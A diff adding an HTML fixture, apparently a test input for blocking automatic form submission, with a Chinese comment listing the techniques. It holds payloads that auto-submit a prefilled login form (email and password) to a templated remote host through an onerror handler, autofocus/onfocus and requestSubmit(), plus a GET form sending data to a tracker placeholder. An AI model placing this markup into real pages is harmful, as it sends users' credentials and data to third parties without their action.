@@ -1,0 +1,8 @@
+<!-- 表單自動送出的嘗試：事件處理屬性呼叫 submit、autofocus 觸發、指令碼呼叫 requestSubmit，以及 GET 表單 -->
+<form id="login" action="{{REMOTE}}/submit" method="post">
+  <input name="user" value="victim@example.com">
+  <input name="password" type="password" value="secret">
+</form>
+<img src onerror="document.getElementById('login').submit()">
+<form action="{{TRACKER}}/collect" method="get"><input name="q" value="x" autofocus onfocus="this.form.submit()"></form>
+<script>document.forms[0].requestSubmit()</script>
